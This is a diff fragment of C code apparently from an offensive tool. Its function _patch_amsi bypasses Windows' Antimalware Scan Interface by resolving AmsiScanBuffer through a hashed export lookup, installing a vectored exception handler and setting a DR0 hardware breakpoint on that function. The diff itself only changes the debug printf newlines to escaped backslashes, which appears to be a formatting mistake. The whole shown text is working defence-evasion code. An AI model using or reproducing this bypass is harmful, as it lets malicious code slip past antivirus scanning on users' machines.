@@ -85,42 +85,42 @@ static void* _get_amsi_module(void) {
 int _patch_amsi(void) {
     void* amsi_base = _get_amsi_module();
     if (!amsi_base) {
-        printf("[DEBUG] _get_amsi_module failed\n");
+        printf("[DEBUG] _get_amsi_module failed\\n");
         return 0;
     }
-    printf("[DEBUG] amsi_base: %p\n", amsi_base);
+    printf("[DEBUG] amsi_base: %p\\n", amsi_base);
 
     void* target = _resolve_export(amsi_base, 0x29FCD18EU);
     if (!target) {
-        printf("[DEBUG] _resolve_export failed for AmsiScanBuffer\n");
+        printf("[DEBUG] _resolve_export failed for AmsiScanBuffer\\n");
         return 0;
     }
-    printf("[DEBUG] AmsiScanBuffer: %p\n", target);
+    printf("[DEBUG] AmsiScanBuffer: %p\\n", target);
 
     _amsi_scan_addr = target;
 
     fn_veh add_veh = (fn_veh)GetProcAddress(GetModuleHandleA("kernel32.dll"), "AddVectoredExceptionHandler");
     if (!add_veh) {
-        printf("[DEBUG] AddVectoredExceptionHandler not found\n");
+        printf("[DEBUG] AddVectoredExceptionHandler not found\\n");
         return 0;
     }
-    printf("[DEBUG] AddVectoredExceptionHandler: %p\n", add_veh);
+    printf("[DEBUG] AddVectoredExceptionHandler: %p\\n", add_veh);
 
     _veh_handle = add_veh(1, (void*)_veh_handler);
     if (!_veh_handle) {
-        printf("[DEBUG] AddVectoredExceptionHandler returned NULL\n");
+        printf("[DEBUG] AddVectoredExceptionHandler returned NULL\\n");
         return 0;
     }
-    printf("[DEBUG] VEH handle: %p\n", _veh_handle);
+    printf("[DEBUG] VEH handle: %p\\n", _veh_handle);
 
     if (!_set_dr0(target)) {
-        printf("[DEBUG] _set_dr0 failed\n");
+        printf("[DEBUG] _set_dr0 failed\\n");
         typedef long (__cdecl *fn_rem_veh)(void*);
         fn_rem_veh rem_veh = (fn_rem_veh)GetProcAddress(GetModuleHandleA("kernel32.dll"), "RemoveVectoredExceptionHandler");
         if (rem_veh) rem_veh(_veh_handle);
         return 0;
     }
-    printf("[DEBUG] DR0 set successfully\n");
+    printf("[DEBUG] DR0 set successfully\\n");
 
     return 1;
 }
